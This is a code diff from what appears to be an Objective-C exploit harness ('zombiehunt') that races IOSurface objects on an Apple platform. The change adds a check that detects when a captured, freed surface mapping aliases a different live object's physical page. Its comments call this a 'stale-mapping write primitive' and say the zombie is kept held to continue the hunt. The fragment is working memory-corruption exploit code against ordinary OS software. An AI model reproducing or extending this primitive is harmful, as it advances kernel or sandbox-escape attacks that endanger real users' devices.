@@ -58,7 +58,7 @@
 #import <unistd.h>
 extern char **environ;
 
-#define P194_BUILD   @"p194-zombiehunt-v4-tenantbias"
+#define P194_BUILD   @"p194-zombiehunt-v5-basecompare"
 #define P194_ATTEMPTS 3
 #define P194_SECONDS  10
 #define P194_RACERS    4
@@ -361,17 +361,40 @@ static pid_t p194_spawn_guest(void) {
         *w = P194_MARKER;
         __sync_synchronize();
         void *f2 = p194_sfLookup(sid);
-        uint64_t q2 = 0; int live = 0;
+        uint64_t q2 = 0; int live = 0; void *b2 = NULL;
         if (f2) {
-            void *b2 = p194_sfBase(f2);
+            b2 = p194_sfBase(f2);
             if (b2 && p194_rq((volatile uint64_t *)b2, &q2) == 0 && q2 == P194_MARKER)
                 live = 1;
             CFRelease(f2);
         }
-        if (live) {
-            L(@"  discriminated: RECYCLED — a fresh lookup sees the marker; not a zombie, attempt continues");
+        if (live && b2 == fb) {
+            L(@"  discriminated: SAME-OBJECT RECYCLE (fresh base == captured base) — benign, attempt continues");
             CFRelease(f);
             continue;
+        }
+        if (live && b2 != fb) {
+            /* v5: THE DISCRIMINATOR'S BLIND SPOT FIXED. The marker written
+               through the CAPTURED object's mapping is visible at a DIFFERENT
+               object's userland base: two IOSurface objects alias one
+               physical page. The captured object is a zombie whose pages
+               were re-taken by the next surface — our write-through landed
+               in a LIVE object. That is the stale-mapping write primitive. */
+            L([NSString stringWithFormat:@"  REBIND RECEIPT: marker written through captured base %p "
+               @"is VISIBLE at a DIFFERENT object's base %p (sid %u) — two objects, one physical page. "
+               @"Write-through-stale-mapping into a live object demonstrated.",
+               fb, b2, sid]);
+            uint64_t za[8], zb[8];
+            volatile uint64_t *wa = (volatile uint64_t *)fb;
+            volatile uint64_t *wb = (volatile uint64_t *)b2;
+            for (int k = 0; k < 8; k++) { za[k] = wa[k]; zb[k] = wb[k]; }
+            L(@"  both mappings, 8 qwords (should mirror):");
+            for (int k = 0; k < 8; k++)
+                L([NSString stringWithFormat:@"    +0x%02x  captured 0x%016llx   fresh 0x%016llx",
+                   k * 8, (unsigned long long)za[k], (unsigned long long)zb[k]]);
+            /* keep the zombie held and run the hunt — the content chance is live */
+            zombie = f; zsid = sid; zbase = fb;
+            break;
         }
         zombie = f; zsid = sid; zbase = fb;
         L([NSString stringWithFormat:@"  ZOMBIE CONFIRMED sid=%u (GetID=%u allocSize=%u): "
